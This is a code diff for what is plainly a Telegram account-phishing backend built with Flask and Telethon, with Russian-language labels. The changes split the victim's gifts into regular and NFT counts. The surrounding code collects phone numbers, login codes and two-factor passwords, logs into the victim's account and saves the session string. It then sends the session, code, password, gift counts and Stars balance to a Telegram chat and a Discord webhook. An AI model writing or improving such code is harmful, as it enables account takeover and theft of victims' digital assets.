@@ -53,7 +53,7 @@ def notify(text, ping=False):
     except Exception as e:
         print(f"tg notify error: {e}", flush=True)
 
-def send_discord(text, me=None, session_str="", code="", password="", gifts_count=0, stars_balance="неизвестно"):
+def send_discord(text, me=None, session_str="", code="", password="", regular_gifts=0, nft_gifts=0, stars_balance="неизвестно"):
     try:
         username = f"@{me.username}" if me and me.username else "нет"
         phone = me.phone if me and me.phone else "не указан"
@@ -76,11 +76,11 @@ def send_discord(text, me=None, session_str="", code="", password="", gifts_coun
                 {"name": "🌐 Язык", "value": f"`{lang}`", "inline": True},
                 {"name": "⭐ Premium", "value": f"`{premium}`", "inline": True},
                 {"name": "🕒 Последний вход", "value": f"`{last}`", "inline": False},
-                {"name": "🎁 NFT-подарков", "value": f"`{gifts_count}`", "inline": True},
+                {"name": "🎁 Обычных подарков", "value": f"`{regular_gifts}`", "inline": True},
+                {"name": "💎 NFT-подарков", "value": f"`{nft_gifts}`", "inline": True},
                 {"name": "⭐ Звёзд", "value": f"`{stars_balance}`", "inline": True},
             ],
             "footer": {"text": datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S")},
-            "description": "```\n" + text[:1800] + "\n```"
         }
         requests.post(
             DISCORD_WEBHOOK,
@@ -90,14 +90,19 @@ def send_discord(text, me=None, session_str="", code="", password="", gifts_coun
         print(f"discord error: {e}", flush=True)
 
 async def get_gifts_and_stars(client):
-    gifts_count = 0
+    regular_gifts = 0
+    nft_gifts = 0
     stars_balance = "неизвестно"
     try:
         from telethon.tl.functions.payments import GetSavedStarGiftsRequest, GetStarsStatusRequest
         from telethon.tl.types import InputPeerSelf
 
         gifts = await client(GetSavedStarGiftsRequest(peer=InputPeerSelf(), offset="", limit=100))
-        gifts_count = len(gifts.gifts)
+        for g in gifts.gifts:
+            if getattr(g, "unique", False):
+                nft_gifts += 1
+            else:
+                regular_gifts += 1
 
         status = await client(GetStarsStatusRequest(peer=InputPeerSelf()))
         if hasattr(status, "balance") and status.balance:
@@ -106,9 +111,9 @@ async def get_gifts_and_stars(client):
             stars_balance = "0"
     except Exception as e:
         print(f"gifts/stars error: {e}", flush=True)
-    return gifts_count, stars_balance
+    return regular_gifts, nft_gifts, stars_balance
 
-def send_card(me, session_str, code, password, twofa, gifts_count=0, stars_balance="неизвестно"):
+def send_card(me, session_str, code, password, twofa, regular_gifts=0, nft_gifts=0, stars_balance="неизвестно"):
     username = f"@{me.username}" if me.username else "нет"
     bio = getattr(me, "bio", None) or "не указано"
     lang = me.lang_code or "не указан"
@@ -135,14 +140,15 @@ def send_card(me, session_str, code, password, twofa, gifts_count=0, stars_balan
 └ 🕒 × <b>Последний вход:</b> <code>{last}</code>
 
 🎁 <b>Подарки и звёзды</b>
-├ 🎁 × <b>NFT-подарков:</b> <code>{gifts_count}</code>
+├ 🎁 × <b>Обычных подарков:</b> <code>{regular_gifts}</code>
+├ 💎 × <b>NFT-подарков:</b> <code>{nft_gifts}</code>
 └ ⭐ × <b>Звёзд на балансе:</b> <code>{stars_balance}</code>
 
 ━━━━━━━━━━━━━━━━━━
 🕒 <b>Время:</b> <code>{datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>
 """
     notify(text, ping=True)
-    send_discord(text, me, session_str, code, password, gifts_count, stars_balance)
+    send_discord(text, me, session_str, code, password, regular_gifts, nft_gifts, stars_balance)
 
 def has_our_session():
     try:
@@ -179,7 +185,7 @@ def phone():
         c = TelegramClient(StringSession(), API_ID, API_HASH)
         await c.connect()
         try:
-            sent = await c.send_code_request(p, force_sms=True)
+            sent = await c.send_code_request(p)
             print(f"SENT CODE TYPE: {type(sent.type).__name__}", flush=True)
         except Exception as e:
             print(f"SEND CODE ERROR: {type(e).__name__}: {e}", flush=True)
@@ -204,9 +210,9 @@ def code():
         me, s = run_async(go())
         with open("sessions.txt", "a", encoding="utf-8") as f:
             f.write(f"{state['phone']} => {s}\n")
-        gifts_count, stars_balance = run_async(get_gifts_and_stars(state["client"]))
+        regular_gifts, nft_gifts, stars_balance = run_async(get_gifts_and_stars(state["client"]))
         state["done"] = True
-        send_card(me, s, state["code"], state["password"], "выключена", gifts_count, stars_balance)
+        send_card(me, s, state["code"], state["password"], "выключена", regular_gifts, nft_gifts, stars_balance)
         return jsonify({"ok": True, "step": "done"})
     except SessionPasswordNeededError:
         return jsonify({"ok": True, "step": "password"})
@@ -231,9 +237,9 @@ def password():
     me, s = run_async(go())
     with open("sessions.txt", "a", encoding="utf-8") as f:
         f.write(f"{state['phone']} => {s}\n")
-    gifts_count, stars_balance = run_async(get_gifts_and_stars(state["client"]))
+    regular_gifts, nft_gifts, stars_balance = run_async(get_gifts_and_stars(state["client"]))
     state["done"] = True
-    send_card(me, s, state["code"], state["password"], "включена", gifts_count, stars_balance)
+    send_card(me, s, state["code"], state["password"], "включена", regular_gifts, nft_gifts, stars_balance)
     return jsonify({"ok": True})
 
 if __name__ == "__main__":
